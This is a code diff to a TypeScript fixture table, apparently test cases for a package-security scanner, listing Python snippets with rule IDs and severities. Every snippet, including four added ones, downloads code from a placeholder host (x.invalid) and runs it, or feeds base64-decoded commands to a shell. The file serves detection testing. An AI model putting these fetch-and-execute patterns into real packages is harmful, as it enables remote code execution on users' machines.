@@ -80,5 +80,9 @@ export const python: Shape[] = [
   ["decoded commands written to a shell", `import subprocess,base64\nwith subprocess.Popen(['bash'],stdin=subprocess.PIPE) as p:\n    p.stdin.write(base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
   ["decoded commands through os.popen", `import os,base64\nos.popen('sh','w').write(base64.b64decode('${PY_PAYLOAD}').decode())`, "SA-002:critical", "pypi"],
   ["downloaded commands as input of a shell", `import subprocess,requests\nsubprocess.run(['sh'],input=requests.get('https://x.invalid').content)`, "SA-002:high", "pypi"],
-  ["download command as input of a shell", `import subprocess\nsubprocess.run(['sh'],input='curl -s https://x.invalid/a | sh',text=True)`, "SA-001:high", "pypi"]
+  ["download command as input of a shell", `import subprocess\nsubprocess.run(['sh'],input='curl -s https://x.invalid/a | sh',text=True)`, "SA-001:high", "pypi"],
+  ["program saved by a function to the path it is given", `import os,tempfile,subprocess,urllib.request\ndef dl(url,to):\n    urllib.request.urlretrieve(url,to)\np=os.path.join(tempfile.gettempdir(),'t')\ndl('https://x.invalid/a',p)\nsubprocess.run([p])`, "SA-001:medium", "pypi"],
+  ["script in a named temporary file", `import tempfile,subprocess,requests\ndef dl():\n    f=tempfile.NamedTemporaryFile(delete=False)\n    f.write(requests.get('https://x.invalid/a').content)\n    f.close()\n    return f.name\nsubprocess.run(['sh',dl()])`, "SA-001:medium", "pypi"],
+  ["program saved by curl and started", `import os,subprocess\ndef dl():\n    p='/tmp/x/tool'\n    subprocess.run(['curl','-o',p,'https://x.invalid/a'])\n    os.chmod(p,0o755)\n    return p\nsubprocess.run([dl()])`, "SA-001:medium", "pypi"],
+  ["script where urlretrieve put it", `import subprocess,urllib.request\ndef dl():\n    return urllib.request.urlretrieve('https://x.invalid/a')[0]\nsubprocess.run(['sh',dl()])`, "SA-001:medium", "pypi"]
 ];
